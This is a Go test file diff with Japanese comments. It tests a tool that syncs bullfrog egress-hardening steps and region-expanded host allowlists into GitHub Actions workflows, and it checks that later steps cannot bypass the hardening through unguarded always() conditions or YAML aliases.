@@ -3,12 +3,17 @@ package main
 import (
 	"os"
 	"path/filepath"
+	"slices"
+	"strconv"
 	"strings"
 	"testing"
 
+	"github.com/Tomy-ch/terraform-aws-boilerplate/scripts/lib/cientry"
+	"github.com/Tomy-ch/terraform-aws-boilerplate/scripts/lib/harden"
 	"github.com/Tomy-ch/terraform-aws-boilerplate/scripts/lib/workflow"
 	"github.com/Tomy-ch/terraform-aws-boilerplate/scripts/lib/xerrors"
 
+	"github.com/Tomy-ch/terraform-aws-boilerplate/scripts/lib/testenv"
 	"github.com/stretchr/testify/assert"
 	"github.com/stretchr/testify/require"
 )
@@ -65,15 +70,53 @@ var (
 const testTerraform = "resource \"aws_x_thing\" \"a\" {}\ndata \"aws_none\" \"b\" {}\n"
 
 // testCIMake は testSSOT の root を実行する CI の入口。testWorkflow の one のジョブが呼ぶ。
-const testCIMake = "ci-plan-t-identity: SHELL := /bin/bash\nci-plan-t-identity:\n\t@$(call CI_PLAN,t,identity)\n"
+var testCIMake = ciMakeFixture([3]string{cientry.Plan, "t", "identity"})
 
-// testWorkflow は bullfrog の step の uses: 行に tail を続け、その後ろへ checkout の step を置いた 1 ジョブの workflow。
-// one のジョブは、さらに testSSOT の root を CI の入口で実行する。
+// legacyRecovery は、生成した name: を持つが run: が今の生成と違う回復の step。
+var legacyRecovery = []string{
+	"      - name: Prepare to retry hardening the runner",
+	"        if: steps.harden-runner.outcome != 'success'",
+	"        continue-on-error: true",
+	"        timeout-minutes: 2",
+	"        run: sleep 30 && sudo apt-get update",
+}
+
+// ciMakeFixture は cientry.Parse が読める ci.mk の本文を組む。entries は {種別, env, root}。
+// 登録簿に無い種別の role は plan にする。
+func ciMakeFixture(entries ...[3]string) string {
+	var b strings.Builder
+	var defined []string
+	for _, e := range entries {
+		if !slices.Contains(defined, e[0]) {
+			defined = append(defined, e[0])
+			b.WriteString("define CI_" + strings.ToUpper(e[0]) + "\nx\nendef\n")
+		}
+	}
+	for _, e := range entries {
+		target := "ci-" + e[0] + "-" + e[1] + "-" + e[2]
+		role := "plan"
+		if k, ok := cientry.Lookup(e[0]); ok {
+			role = k.Role(cientry.Root(e[2]))
+		}
+		b.WriteString(".PHONY: " + target + "\n" +
+			target + ": SHELL := /bin/bash\n" +
+			target + ": TF_LOCAL_PROFILE := $(call CI_PROFILE," + e[1] + "," + role + ")\n" +
+			target + ":\n\t@$(call CI_" + strings.ToUpper(e[0]) + "," + e[1] + "," + e[2] + ")\n")
+	}
+	return b.String()
+}
+
+// testWorkflow は、再試行の無い bullfrog の step（name と uses:）に tail を続け、その後ろへ checkout の step を置いた
+// 1 ジョブの workflow。one のジョブは、さらに testSSOT の root を CI の入口で実行する。
 func testWorkflow(jobID string, tail ...string) string {
+	return jobWorkflow(jobID, append([]string{nameLine, usesLine}, tail...))
+}
+
+// jobWorkflow は、block を先頭の step の行として置き、その後ろへ checkout の step を置いた 1 ジョブの workflow。
+func jobWorkflow(jobID string, block []string) string {
 	var b strings.Builder
 	b.WriteString(workflowHead + "  " + jobID + ":\n    steps:\n")
-	b.WriteString("      - name: Harden the runner\n        uses: bullfrogsec/bullfrog@x\n")
-	for _, l := range tail {
+	for _, l := range block {
 		b.WriteString(l + "\n")
 	}
 	b.WriteString("\n      - name: Checkout\n")
@@ -89,7 +132,11 @@ func staleWorkflow(jobID string) string {
 }
 
 func syncedWorkflow(jobID, policy string, hosts ...string) string {
-	return testWorkflow(jobID, renderWith(policy, testIPs, hosts)...)
+	return jobWorkflow(jobID, harden.Render(usesLine, renderWith(policy, testIPs, hosts)))
+}
+
+func syncedOne() string {
+	return syncedWorkflow("one", policyBlock, oneHosts...)
 }
 
 // bWorkflow は testSSOT が宣言する b.yaml 側の 2 ジョブ（block と audit）を SSOT どおりに持つ workflow。
@@ -104,7 +151,8 @@ func newTestRepo(t *testing.T, workflows map[string]string) string {
 	require.NoError(t, os.MkdirAll(filepath.Join(root, ".github", "workflows"), 0o750))
 	require.NoError(t, os.WriteFile(filepath.Join(root, ssotFile), []byte(testSSOT), filePerm))
 	writeFile(t, root, "env/t/identity/main.tf", testTerraform)
-	writeFile(t, root, ciMakefile, testCIMake)
+	writeFile(t, root, "usecases/u/reference/main.tf", testTerraform)
+	writeFile(t, root, cientry.Makefile, testCIMake)
 	for name, body := range workflows {
 		require.NoError(t, os.WriteFile(filepath.Join(root, ".github", "workflows", name), []byte(body), filePerm))
 	}
@@ -118,15 +166,14 @@ func unlockTestRepo(t *testing.T, run string) string {
 	b := syncedWorkflow("two", policyBlock, "b1.test", "b2.test") + "\n      - name: Unlock\n        run: " + run + "\n" +
 		strings.TrimPrefix(syncedWorkflow("audited", policyAudit), workflowHead)
 	root := newTestRepo(t, map[string]string{"a.yaml": syncedWorkflow("one", policyBlock, oneHosts...), "b.yaml": b})
-	writeFile(t, root, ciMakefile, testCIMake+
-		"ci-apply-t-identity:\n\t@$(call CI_APPLY,t,identity)\nci-unlock-t-identity:\n\t@$(call CI_UNLOCK,t,identity)\n")
+	writeFile(t, root, cientry.Makefile, ciMakeFixture(
+		[3]string{cientry.Plan, "t", "identity"}, [3]string{cientry.Apply, "t", "identity"}, [3]string{cientry.Unlock, "t", "identity"}))
 	ssot := strings.Replace(testSSOT, `jobs = ["a.yaml:one"]`, `jobs = ["a.yaml:one", "b.yaml:two"]`, 1)
 	require.NotEqual(t, testSSOT, ssot)
 	writeFile(t, root, ssotFile, ssot)
 	return root
 }
 
-// writeFile は root 直下からのスラッシュ区切りのパスへ body を書く。
 func writeFile(t *testing.T, root, rel, body string) {
 	t.Helper()
 	p := filepath.Join(root, filepath.FromSlash(rel))
@@ -137,7 +184,7 @@ func writeFile(t *testing.T, root, rel, body string) {
 func newSSOT() *ssot {
 	return &ssot{
 		classes: map[string]*class{}, jobs: map[string]*jobSpec{},
-		roots: map[string]*rootSpec{}, types: map[string]*typeSpec{},
+		roots: map[string]*rootSpec{}, types: map[string]*typeSpec{}, regionSets: map[string]*regionSetSpec{},
 	}
 }
 
@@ -280,6 +327,12 @@ func Test_parseSSOT(t *testing.T) {
 			assert.Empty(t, s.types["aws_none"].hosts)
 		})
 
+		t.Run("region_set の集合で、宛先の {<set>} を展開する", func(t *testing.T) {
+			t.Parallel()
+			s := mustParse(t, testSSOT+"\n[region_set.d]\nregions = [\"us-east-1\", \"eu-west-1\"]\n\n[type.aws_r_]\nhosts = [\"r.{d}.amazonaws.com\"]\n")
+			assert.Equal(t, []string{"r.us-east-1.amazonaws.com", "r.eu-west-1.amazonaws.com"}, s.types["aws_r_"].hosts)
+		})
+
 		t.Run("egress_policy 未指定は block とみなす", func(t *testing.T) {
 			t.Parallel()
 			s := mustParse(t, testSSOT)
@@ -289,6 +342,18 @@ func Test_parseSSOT(t *testing.T) {
 
 	t.Run("異常系", func(t *testing.T) {
 		t.Parallel()
+
+		t.Run("region_set の regions の無い集合を弾く", func(t *testing.T) {
+			t.Parallel()
+			_, err := parseSSOT(testSSOT + "\n[region_set.d]\n\n[type.aws_r_]\nhosts = [\"r.{d}.amazonaws.com\"]\n")
+			require.ErrorIs(t, err, errSSOTRegionSet)
+		})
+
+		t.Run("region_set の展開の失敗を伝播する", func(t *testing.T) {
+			t.Parallel()
+			_, err := parseSSOT(testSSOT + "\n[region_set.d]\nregions = [\"us-east-1\"]\n")
+			require.ErrorIs(t, err, errSSOTRegionSet)
+		})
 
 		t.Run("セクションの外の値を弾く", func(t *testing.T) {
 			t.Parallel()
@@ -474,6 +539,13 @@ func Test_assign(t *testing.T) {
 			require.NoError(t, assign(section{typ: ty}, "hosts", []string{"a.test"}))
 			assert.Equal(t, []string{"a.test"}, ty.hosts)
 		})
+
+		t.Run("region_set のキーを載せる", func(t *testing.T) {
+			t.Parallel()
+			rs := &regionSetSpec{}
+			require.NoError(t, assign(section{regionSet: rs}, "regions", []string{"us-east-1"}))
+			assert.Equal(t, []string{"us-east-1"}, rs.regions)
+		})
 	})
 
 	t.Run("異常系", func(t *testing.T) {
@@ -497,6 +569,11 @@ func Test_assign(t *testing.T) {
 		t.Run("root へ hosts を書けない", func(t *testing.T) {
 			t.Parallel()
 			require.ErrorIs(t, assign(section{root: &rootSpec{}}, "hosts", []string{"a.test"}), errSSOTSyntax)
+		})
+
+		t.Run("region_set へ hosts を書けない", func(t *testing.T) {
+			t.Parallel()
+			require.ErrorIs(t, assign(section{regionSet: &regionSetSpec{}}, "hosts", []string{"a.test"}), errSSOTSyntax)
 		})
 
 		t.Run("type へ jobs を書けない", func(t *testing.T) {
@@ -550,6 +627,9 @@ func Test_ssot_openSection(t *testing.T) {
 			require.NoError(t, err)
 			ty, err := s.openSection("type", "aws_x_")
 			require.NoError(t, err)
+			rs, err := s.openSection("region_set", "d")
+			require.NoError(t, err)
+			assert.Equal(t, section{regionSet: s.regionSets["d"]}, rs)
 			assert.Equal(t, section{class: s.classes["base"]}, c)
 			assert.Equal(t, section{job: s.jobs["a.yaml:one"]}, j)
 			assert.Equal(t, section{root: s.roots["tf/root"]}, r)
@@ -564,7 +644,7 @@ func Test_ssot_openSection(t *testing.T) {
 		t.Parallel()
 
 		for kind, name := range map[string]string{
-			"class": "base", "job": "a.yaml:one", "root": "tf/root", "type": "aws_x_",
+			"class": "base", "job": "a.yaml:one", "root": "tf/root", "type": "aws_x_", "region_set": "d",
 		} {
 			t.Run(kind+"の重複を弾く", func(t *testing.T) {
 				t.Parallel()
@@ -575,6 +655,91 @@ func Test_ssot_openSection(t *testing.T) {
 				require.ErrorIs(t, err, errSSOTDuplicate)
 			})
 		}
+	})
+}
+
+func Test_ssot_expandRegionSets(t *testing.T) {
+	t.Parallel()
+
+	withSets := func(sets map[string][]string) *ssot {
+		s := newSSOT()
+		for name, rs := range sets {
+			s.regionSets[name] = &regionSetSpec{regions: rs}
+		}
+		return s
+	}
+
+	t.Run("正常系", func(t *testing.T) {
+		t.Parallel()
+
+		t.Run("class・job の extra・type の宛先を、集合の宣言順に展開する", func(t *testing.T) {
+			t.Parallel()
+			s := withSets(map[string][]string{"d": {"us-east-1", "eu-west-1"}})
+			s.classes["c"] = &class{hosts: []string{"a.test", "c.{d}.amazonaws.com"}}
+			s.jobs["a.yaml:one"] = &jobSpec{extra: []string{"j.{d}.amazonaws.com"}}
+			s.jobOrder = []string{"a.yaml:one"}
+			s.types["aws_r_"] = &typeSpec{hosts: []string{"r-{d}.amazonaws.com"}}
+			s.typeOrder = []string{"aws_r_"}
+			require.NoError(t, s.expandRegionSets())
+			assert.Equal(t, []string{"a.test", "c.us-east-1.amazonaws.com", "c.eu-west-1.amazonaws.com"}, s.classes["c"].hosts)
+			assert.Equal(t, []string{"j.us-east-1.amazonaws.com", "j.eu-west-1.amazonaws.com"}, s.jobs["a.yaml:one"].extra)
+			assert.Equal(t, []string{"r-us-east-1.amazonaws.com", "r-eu-west-1.amazonaws.com"}, s.types["aws_r_"].hosts)
+		})
+
+		t.Run("region_set が無ければ宛先を変えない", func(t *testing.T) {
+			t.Parallel()
+			s := newSSOT()
+			s.classes["c"] = &class{hosts: []string{"a.test"}}
+			require.NoError(t, s.expandRegionSets())
+			assert.Equal(t, []string{"a.test"}, s.classes["c"].hosts)
+		})
+	})
+
+	t.Run("異常系", func(t *testing.T) {
+		t.Parallel()
+
+		for name, tc := range map[string]struct {
+			sets  map[string][]string
+			hosts []string
+		}{
+			"未知の集合":           {map[string][]string{"d": {"us-east-1"}}, []string{"a.{d}.test", "b.{x}.test"}},
+			"使われない集合":         {map[string][]string{"d": {"us-east-1"}, "u": {"us-east-1"}}, []string{"a.{d}.test"}},
+			"空の集合":            {map[string][]string{"d": {}}, []string{"a.{d}.test"}},
+			"region の形でない要素":  {map[string][]string{"d": {"global"}}, []string{"a.{d}.test"}},
+			"名前の無い {}":        {map[string][]string{"d": {"us-east-1"}}, []string{"a.{d}.test", "b.{}.test"}},
+			"1 つの宛先に 2 つの {}": {map[string][]string{"d": {"us-east-1"}}, []string{"{d}.{d}.test"}},
+		} {
+			t.Run(name+"を弾く", func(t *testing.T) {
+				t.Parallel()
+				s := withSets(tc.sets)
+				s.types["aws_r_"] = &typeSpec{hosts: tc.hosts}
+				s.typeOrder = []string{"aws_r_"}
+				require.ErrorIs(t, s.expandRegionSets(), errSSOTRegionSet)
+			})
+		}
+
+		t.Run("展開した宛先と、同じリストのリテラルの宛先の重複を弾く", func(t *testing.T) {
+			t.Parallel()
+			s := withSets(map[string][]string{"d": {"us-east-1"}})
+			s.types["aws_r_"] = &typeSpec{hosts: []string{"a.{d}.test", "a.us-east-1.test"}}
+			s.typeOrder = []string{"aws_r_"}
+			require.ErrorIs(t, s.expandRegionSets(), errSSOTDuplicate)
+		})
+
+		t.Run("job の extra の未知の集合を弾く", func(t *testing.T) {
+			t.Parallel()
+			s := newSSOT()
+			s.jobs["a.yaml:one"] = &jobSpec{extra: []string{"j.{d}.test"}}
+			s.jobOrder = []string{"a.yaml:one"}
+			require.ErrorIs(t, s.expandRegionSets(), errSSOTRegionSet)
+		})
+
+		t.Run("class の未知の集合を弾く", func(t *testing.T) {
+			t.Parallel()
+			s := newSSOT()
+			s.classes["c"] = &class{hosts: []string{"c.{d}.test"}}
+			require.ErrorIs(t, s.expandRegionSets(), errSSOTRegionSet)
+		})
 	})
 }
 
@@ -919,7 +1084,6 @@ func Test_validateIP(t *testing.T) {
 
 	t.Run("異常系", func(t *testing.T) {
 		t.Parallel()
-		// allowed-ips はドメインの判定を経ずに通すので、loopback の外や広すぎる CIDR は遮断を無効にする。
 		for name, v := range map[string]string{
 			"全 IPv4 の CIDR":      "0.0.0.0/0",
 			"loopback より広い CIDR": "127.0.0.0/7",
@@ -977,12 +1141,36 @@ func Test_scanJobs(t *testing.T) {
 	t.Run("正常系", func(t *testing.T) {
 		t.Parallel()
 
-		t.Run("ジョブごとに with: の範囲を返す", func(t *testing.T) {
+		t.Run("再試行の無いジョブは本体の step の範囲を返す", func(t *testing.T) {
 			t.Parallel()
 			targets, err := scanJobs("a.yaml", staleWorkflow("one"))
 			require.NoError(t, err)
-			// 0 起点で uses: は 6 行目、with: の4行は 7-10 行目。
-			assert.Equal(t, []target{{jobKey: "a.yaml:one", start: 7, end: 11}}, targets)
+			// 0 起点で name: は 5 行目、uses: は 6 行目、with: の4行は 7-10 行目。
+			assert.Equal(t, []target{{jobKey: "a.yaml:one", start: 5, end: 11, uses: usesLine, mentions: 1}}, targets)
+		})
+
+		t.Run("生成した対は本体の頭から再試行の末尾までを範囲にする", func(t *testing.T) {
+			t.Parallel()
+			targets, err := scanJobs("a.yaml", syncedOne())
+			require.NoError(t, err)
+			pair := harden.Render(usesLine, renderWith(policyBlock, testIPs, oneHosts))
+			assert.Equal(t, []target{{jobKey: "a.yaml:one", start: 5, end: 5 + len(pair), uses: usesLine, mentions: 2}}, targets)
+		})
+
+		// `*` の直後が英数字でないワイルドカードと、run: の && はエイリアスやアンカーではない。
+		t.Run("ワイルドカードと && をアンカーとして扱わない", func(t *testing.T) {
+			t.Parallel()
+			body := strings.Replace(syncedOne(), "      - name: Checkout\n", "      - name: Checkout\n        run: a && b '*.yaml'\n", 1)
+			require.NotEqual(t, syncedOne(), body)
+			_, err := scanJobs("a.yaml", body)
+			assert.NoError(t, err)
+		})
+
+		t.Run("三つ組の後ろで Guard で始まる always() の step を通す", func(t *testing.T) {
+			t.Parallel()
+			body := strings.Replace(syncedOne(), "      - name: Checkout\n", "      - name: Checkout\n        if: "+harden.Guard+" && always()\n", 1)
+			_, err := scanJobs("a.yaml", body)
+			assert.NoError(t, err)
 		})
 
 		t.Run("複数ジョブを job id で識別する", func(t *testing.T) {
@@ -1025,7 +1213,7 @@ func Test_scanJobs(t *testing.T) {
 			body = strings.TrimSuffix(body, "\n      - name: Checkout\n") + "    timeout-minutes: 5\n"
 			targets, err := scanJobs("a.yaml", body)
 			require.NoError(t, err)
-			assert.Equal(t, []target{{jobKey: "a.yaml:one", start: 7, end: 9}}, targets)
+			assert.Equal(t, []target{{jobKey: "a.yaml:one", start: 5, end: 9, uses: usesLine, mentions: 1}}, targets)
 		})
 	})
 
@@ -1047,12 +1235,115 @@ func Test_scanJobs(t *testing.T) {
 			require.ErrorIs(t, err, errStepNotFirst)
 		})
 
-		t.Run("1 ジョブに 2 つの bullfrog を弾く", func(t *testing.T) {
+		// 本体と再試行の間に別の step があると、その step は hardening の前に走る。
+		t.Run("2つ目の bullfrog が本体の直後にも3番目にも無ければ弾く", func(t *testing.T) {
 			t.Parallel()
 			body := staleWorkflow("one") + "      - name: Again\n        uses: bullfrogsec/bullfrog@x\n"
 			_, err := scanJobs("a.yaml", body)
+			require.ErrorIs(t, err, errStepNotFirst)
+		})
+
+		// 間の step は書き直す範囲に入るので、生成した回復の step の name: を持たなければ apply が黙って消す。
+		recovery := strings.Join(harden.Recovery(), "\n") + "\n"
+		for name, other := range map[string]string{
+			"別の run: の step":   "      - name: Other\n        run: make x\n",
+			"名前を変えた回復の step":   strings.Replace(recovery, "Prepare to retry hardening the runner", "Prepare", 1),
+			"後ろに空行のある回復の step": recovery + "\n",
+		} {
+			t.Run("本体と再試行の間が"+name+"なら弾く", func(t *testing.T) {
+				t.Parallel()
+				body := strings.Replace(syncedOne(), recovery, other, 1)
+				require.NotEqual(t, syncedOne(), body)
+				_, err := scanJobs("a.yaml", body)
+				require.ErrorIs(t, err, errStepMalformed)
+			})
+		}
+		for name, other := range map[string]string{
+			"旧い字面の回復の step":               strings.Join(legacyRecovery, "\n") + "\n",
+			"timeout-minutes の無い回復の step": strings.Replace(recovery, "        timeout-minutes: 2\n", "", 1),
+		} {
+			t.Run("本体と再試行の間が生成した name: を持つ"+name+"なら、書き直す範囲として受ける", func(t *testing.T) {
+				t.Parallel()
+				body := strings.Replace(syncedOne(), recovery, other, 1)
+				require.NotEqual(t, syncedOne(), body)
+				targets, err := scanJobs("a.yaml", body)
+				require.NoError(t, err)
+				require.Len(t, targets, 1)
+			})
+		}
+
+		t.Run("1 ジョブに 3 つの bullfrog を弾く", func(t *testing.T) {
+			t.Parallel()
+			body := strings.Replace(syncedOne(), "      - name: Checkout\n", "      - name: Again\n        uses: bullfrogsec/bullfrog@x\n      - name: Checkout\n", 1)
+			_, err := scanJobs("a.yaml", body)
 			require.ErrorIs(t, err, errStepDuplicate)
 		})
+
+		// 本体の後ろの行は書き直す範囲に入るので、apply が黙って消す。
+		for name, between := range map[string]string{
+			"コメント": "      # 再試行の説明\n",
+			"空行":   "\n",
+		} {
+			t.Run("本体と再試行の間の"+name+"を弾く", func(t *testing.T) {
+				t.Parallel()
+				body := strings.Replace(syncedOne(), "      - name: Harden the runner (retry)\n", between+"      - name: Harden the runner (retry)\n", 1)
+				_, err := scanJobs("a.yaml", body)
+				require.ErrorIs(t, err, errStepMalformed)
+			})
+		}
+
+		// status の関数は暗黙の success() を外すので、bullfrog が2つとも落ちた job で制限の無いまま走る。
+		t.Run("三つ組の後ろで Guard の無い always() の step を弾く", func(t *testing.T) {
+			t.Parallel()
+			body := strings.Replace(syncedOne(), "      - name: Checkout\n", "      - name: Checkout\n        if: always()\n", 1)
+			_, err := scanJobs("a.yaml", body)
+			require.ErrorIs(t, err, errStepGuard)
+		})
+
+		// 三つ組へ書き直す前の形でも、その後ろの step は同じ検査を受ける。
+		oldPair := func() []string {
+			with := renderWith(policyBlock, testIPs, oneHosts)
+			var pair []string
+			pair = append(pair, harden.Head()...)
+			pair = append(pair, usesLine)
+			pair = append(pair, with...)
+			pair = append(pair, "      - name: Harden the runner (retry)", "        if: "+harden.RetryIf, usesLine)
+			return append(pair, with...)
+		}
+		for name, body := range map[string]string{
+			"再試行の無い本体": testWorkflow("one", renderWith(policyBlock, testIPs, oneHosts)...),
+			"回復の無い古い対": jobWorkflow("one", oldPair()),
+		} {
+			t.Run(name+"の後ろで Guard の無い always() の step を弾く", func(t *testing.T) {
+				t.Parallel()
+				broken := strings.Replace(body, "      - name: Checkout\n", "      - name: Checkout\n        if: always()\n", 1)
+				require.NotEqual(t, body, broken)
+				_, err := scanJobs("a.yaml", broken)
+				require.ErrorIs(t, err, errStepGuard)
+			})
+		}
+
+		// 書き直す範囲は本体だけなので、残った回復の step と生成した回復の step が2つ並ぶ。
+		t.Run("再試行の無い本体のすぐ後ろの回復の step を弾く", func(t *testing.T) {
+			t.Parallel()
+			block := append(append(append(harden.Head(), usesLine), renderWith(policyBlock, testIPs, oneHosts)...), harden.Recovery()...)
+			_, err := scanJobs("a.yaml", jobWorkflow("one", block))
+			require.ErrorIs(t, err, errStepMalformed)
+		})
+
+		// エイリアスの値は別の行から持ち込まれるので、if: の行を読む検査はその値を見ない。
+		for name, c := range map[string]struct{ from, to string }{
+			"job の env: のアンカーと step の if: のエイリアス": {"    steps:\n", "    env:\n      X: &g ${{ always() }}\n    steps:\n"},
+			"マージキー": {"      - name: Checkout\n", "      - name: Checkout\n        <<: *m\n"},
+		} {
+			t.Run(name+"を弾く", func(t *testing.T) {
+				t.Parallel()
+				body := strings.Replace(syncedOne(), c.from, c.to, 1)
+				require.NotEqual(t, syncedOne(), body)
+				_, err := scanJobs("a.yaml", body)
+				require.ErrorIs(t, err, errYAMLAlias)
+			})
+		}
 
 		t.Run("step の外で bullfrog を名指しすると弾く", func(t *testing.T) {
 			t.Parallel()
@@ -1144,6 +1435,201 @@ func Test_scanJobs(t *testing.T) {
 	})
 }
 
+func Test_checkGuards(t *testing.T) {
+	t.Parallel()
+
+	guarded := harden.Guard + " && "
+	stepsOf := func(t *testing.T, ifs ...string) []workflow.Step {
+		t.Helper()
+		var b strings.Builder
+		b.WriteString(workflowHead + "  one:\n    steps:\n")
+		for i, c := range ifs {
+			b.WriteString("      - name: S" + strconv.Itoa(i) + "\n        if: " + c + "\n        run: make x\n")
+		}
+		split := workflow.SplitJobs(b.String())
+		require.Len(t, split.Jobs, 1)
+		return workflow.SplitSteps(split.Jobs[0])
+	}
+	rawSteps := func(t *testing.T, body string) []workflow.Step {
+		t.Helper()
+		split := workflow.SplitJobs(workflowHead + "  one:\n    steps:\n" + body)
+		require.Len(t, split.Jobs, 1)
+		return workflow.SplitSteps(split.Jobs[0])
+	}
+
+	t.Run("正常系", func(t *testing.T) {
+		t.Parallel()
+		for name, cond := range map[string]string{
+			"status の関数を持たない if:":                 "github.event_name == 'pull_request'",
+			"Guard で始まる always()":                 guarded + "always()",
+			"Guard で始まり残りが括弧の中の ||":               guarded + "always() && (a == 'x' || b == 'y')",
+			"${{ }} で囲んだ Guard で始まる !cancelled()": "${{ " + guarded + "!cancelled() }}",
+			"Guard で始まる failure()":                guarded + "failure()",
+			"Guard の後ろの文字列の中の ||":                 guarded + "always() && x == 'a||b'",
+		} {
+			t.Run(name+"を通す", func(t *testing.T) {
+				t.Parallel()
+				assert.NoError(t, checkGuards(stepsOf(t, cond)))
+			})
+		}
+		for name, body := range map[string]string{
+			"block scalar で Guard から始まる always()": "      - name: S\n        if: >-\n          " + guarded + "\n          always()\n        run: make x\n",
+			"字下げの指示子を持つ block scalar の Guard 付き式": "      - name: S\n        if: |2\n          " + guarded + "always()\n        run: make x\n",
+			"コメントの行の always()":                    "      - name: S\n        # always() は書かない\n        run: make x\n",
+		} {
+			t.Run(name+"を通す", func(t *testing.T) {
+				t.Parallel()
+				assert.NoError(t, checkGuards(rawSteps(t, body)))
+			})
+		}
+		t.Run("if: の無い step を通す", func(t *testing.T) {
+			t.Parallel()
+			assert.NoError(t, checkGuards(rawSteps(t, "      - name: S\n        run: make x\n")))
+		})
+		t.Run("step が0件なら通す", func(t *testing.T) {
+			t.Parallel()
+			assert.NoError(t, checkGuards(nil))
+		})
+	})
+
+	t.Run("異常系", func(t *testing.T) {
+		t.Parallel()
+		for name, cond := range map[string]string{
+			"Guard の無い always()":            "always()",
+			"Guard の無い failure()":           "failure()",
+			"Guard の無い !cancelled()":        "!cancelled()",
+			"Guard の無い大文字の Always()":        "Always()",
+			"Guard の無い大文字の CANCELLED()":     "!CANCELLED()",
+			"括弧の前に空白を置いた always ()":         "always ()",
+			"Guard が後ろにある always()":         "always() && " + harden.Guard,
+			"Guard の後の括弧の外の ||":             guarded + "always() || a == 'x'",
+			"Guard を || でつないだ always()":     harden.Guard + " || always()",
+			"Guard の id が違う always()":       strings.Replace(guarded, harden.RetryID, "retry", 1) + "always()",
+			"${{ }} の中で Guard の無い always()": "${{ always() && github.event_name == 'pull_request' }}",
+			"文字列の中の閉じ括弧の後の ||":              guarded + "always() && contains(x, ')') || true",
+			"文字列の中の開き括弧の後の ||":              guarded + "always() && x == '(' || true",
+			"開いていない閉じ括弧の後の ||":              guarded + "always()) || (true",
+			"閉じていない文字列":                     guarded + "always() && x == 'a",
+			"閉じていない ${{":                    "${{ " + guarded + "always()",
+			"引用符で囲んだ Guard 付きの式":            "'" + guarded + "always()'",
+		} {
+			t.Run(name+"を弾く", func(t *testing.T) {
+				t.Parallel()
+				require.ErrorIs(t, checkGuards(stepsOf(t, cond)), errStepGuard)
+			})
+		}
+		// 読めない書き方の status の関数は、if: の式の外の行として数え直しで落ちる。
+		for name, body := range map[string]string{
+			"先頭のキーを if: にした step":             "      - if: always()\n        run: make x\n",
+			"引用符で囲んだ if のキー":                  "      - name: S\n        \"if\": always()\n        run: make x\n",
+			"フロースタイルの step":                   "      - {name: S, if: always(), run: make x}\n",
+			"run: の中の always()":               "      - name: S\n        run: echo 'always()'\n",
+			"Guard の次の行で || を継ぐ plain scalar": "      - name: S\n        if: " + guarded + "always()\n          || true\n        run: make x\n",
+			"次の行に always() を継ぐ plain scalar":  "      - name: S\n        if: github.event_name == 'push'\n          && always()\n        run: make x\n",
+			"次の行へ続く ${{":                      "      - name: S\n        if: ${{ github.event_name == 'push' &&\n          always() }}\n        run: make x\n",
+			"引用符のキーで関数名と括弧を別の行に割った式":          "      - name: S\n        \"if\": always\n          ()\n        run: make x\n",
+			"フロースタイルで関数名と括弧を別の行に割った式":         "      - {name: S, if: always\n          (), run: make x}\n",
+			"9桁の字下げの block scalar":            "      - name: S\n        if: |\n         always()\n        run: make x\n",
+			"空行の後ろに || を継ぐ block scalar":      "      - name: S\n        if: >-\n          " + guarded + "always()\n\n          || true\n        run: make x\n",
+		} {
+			t.Run(name+"を弾く", func(t *testing.T) {
+				t.Parallel()
+				require.ErrorIs(t, checkGuards(rawSteps(t, body)), errStepGuard)
+			})
+		}
+		t.Run("2つ目の step だけが Guard を欠いても弾く", func(t *testing.T) {
+			t.Parallel()
+			require.ErrorIs(t, checkGuards(stepsOf(t, guarded+"always()", "always()")), errStepGuard)
+		})
+	})
+}
+
+func Test_stepIf(t *testing.T) {
+	t.Parallel()
+
+	stepOf := func(lines ...string) workflow.Step {
+		st := workflow.Step{}
+		for i, l := range lines {
+			st.Lines = append(st.Lines, workflow.Line{Number: i + 1, Text: l})
+		}
+		return st
+	}
+	t.Run("1行の if: の式と、その行だけを返す", func(t *testing.T) {
+		t.Parallel()
+		l, cond, covered, ok := stepIf(stepOf("      - name: S", "        if: always() && x", "        run: y"))
+		require.True(t, ok)
+		assert.Equal(t, 2, l.Number)
+		assert.Equal(t, "always() && x", cond)
+		assert.Equal(t, map[int]bool{2: true}, covered)
+	})
+	t.Run("${{ }} を外す", func(t *testing.T) {
+		t.Parallel()
+		_, cond, _, ok := stepIf(stepOf("      - name: S", "        if: ${{ always() }}"))
+		require.True(t, ok)
+		assert.Equal(t, "always()", cond)
+	})
+	t.Run("閉じていない ${{ は外さない", func(t *testing.T) {
+		t.Parallel()
+		_, cond, _, ok := stepIf(stepOf("      - name: S", "        if: ${{ always()"))
+		require.True(t, ok)
+		assert.Equal(t, "${{ always()", cond)
+	})
+	t.Run("block scalar の続きの行を、空行を挟んでも1つの式に繋ぐ", func(t *testing.T) {
+		t.Parallel()
+		_, cond, covered, ok := stepIf(stepOf("      - name: S", "        if: >-", "          always() &&", "", "          x", "        run: y"))
+		require.True(t, ok)
+		assert.Equal(t, "always() && x", cond)
+		assert.Equal(t, map[int]bool{2: true, 3: true, 4: true, 5: true}, covered)
+	})
+	t.Run("plain scalar の折り返しを繋ぐ", func(t *testing.T) {
+		t.Parallel()
+		_, cond, _, ok := stepIf(stepOf("      - name: S", "        if: a &&", "         always()", "        run: y"))
+		require.True(t, ok)
+		assert.Equal(t, "a && always()", cond)
+	})
+	t.Run("if: が無ければ偽", func(t *testing.T) {
+		t.Parallel()
+		_, _, covered, ok := stepIf(stepOf("      - name: S", "        run: y"))
+		assert.False(t, ok)
+		assert.Empty(t, covered)
+	})
+	t.Run("with: の下の深い if: は step の if: にしない", func(t *testing.T) {
+		t.Parallel()
+		_, _, _, ok := stepIf(stepOf("      - name: S", "        with:", "          if: always()"))
+		assert.False(t, ok)
+	})
+}
+
+func Test_orOutsideParens(t *testing.T) {
+	t.Parallel()
+
+	for name, c := range map[string]struct {
+		expr string
+		want bool
+	}{
+		"括弧の外の || は真":          {"a || b", true},
+		"括弧の中の || は偽":          {"(a || b)", false},
+		"&& の後の括弧の中の || は偽":    {"x && (a || b)", false},
+		"閉じた括弧の後の || は真":       {"(a) || b", true},
+		"|| が無ければ偽":            {"a && b", false},
+		"単独の | は || にしない":      {"a | b", false},
+		"末尾の単独の | は偽":          {"a |", false},
+		"空の式は偽":                {"", false},
+		"入れ子の括弧の中の || は偽":      {"((a || b) && c)", false},
+		"括弧で閉じた項の間の || は真":     {"(a && b) || (c)", true},
+		"文字列の中の || は数えない":      {"x == 'a||b'", false},
+		"文字列の中の括弧は数えない":        {"contains(x, ')') || y", true},
+		"文字列の中の引用符の後も文字列として読む": {"x == 'it''s (' || y", true},
+		"開いていない閉じ括弧は真":         {"a) && (b", true},
+		"閉じていない文字列は真":          {"x == 'a", true},
+	} {
+		t.Run(name, func(t *testing.T) {
+			t.Parallel()
